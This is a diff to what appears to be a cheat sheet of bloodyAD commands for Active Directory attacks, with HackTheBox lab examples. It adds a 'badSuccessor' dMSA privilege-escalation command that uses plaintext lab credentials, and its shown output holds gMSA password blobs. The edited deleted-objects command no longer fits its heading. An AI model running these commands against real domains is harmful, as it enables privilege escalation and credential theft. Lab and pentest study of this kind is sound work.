@@ -198,11 +198,11 @@ $ bloodyAD --host dc01.tombwatcher.htb -d tombwatcher.htb -u henry -p 'H3nry_987
 
 ### Find Deleted Objects
 ```
-bloodyAD --host $dc -d $domain -u $username -p $password get writable --include-del
+bloodyAD --host $dc -d $domain -u $username -p $password get writable
 ```
 Example:
 ```
-$ bloodyAD --host dc.voleur.htb -d voleur.htb -u svc_ldap -p M1XyC9pW7qT5Vn -k get writable --include-del
+$ bloodyAD --host dc.voleur.htb -d voleur.htb -u svc_ldap -p M1XyC9pW7qT5Vn -k get writable
 
 distinguishedName: CN=Todd Wolfe\\0ADEL:1c6b1deb-c372-4cbb-87b1-15031de169db,CN=Deleted Objects,DC=voleur,DC=htb
 permission: CREATE_CHILD; WRITE
@@ -316,6 +316,15 @@ distinguishedName: CN=Pong_gMSA,CN=Managed Service Accounts,DC=pong,DC=htb
 msDS-ManagedPassword: AQAAACQCAAAQABIBFAIcAnhZG1ix0PWawJDVD5CKMgZ7hrJ18mTj...[SNIP]
 msDS-ManagedPasswordId: AQAAAEtEU0sCAAAAbAEAAAIAAAAAAAAAM1Hudw9yHvOOVt4ob5...[SNIP]
 sAMAccountName: Pong_gMSA$
+```
+
+### add badSuccessor
+```
+bloodyAD --host $dc -d $domain -u $username -p $password add badSuccessor $hostname -t $target_DN --ou $DMSA_object_OU --prepatch
+```
+Example:
+```
+bloodyAD --host 10.129.16.147 -d checkpoint.htb -u alex.turner -p 'Checkpoint2024!' add badSuccessor pwnsvc -t 'CN=svc_deploy,OU=ServiceAccounts,DC=checkpoint,DC=htb' --ou 'OU=Employees,DC=checkpoint,DC=htb' --prepatch
 ```
 
 ### Notes
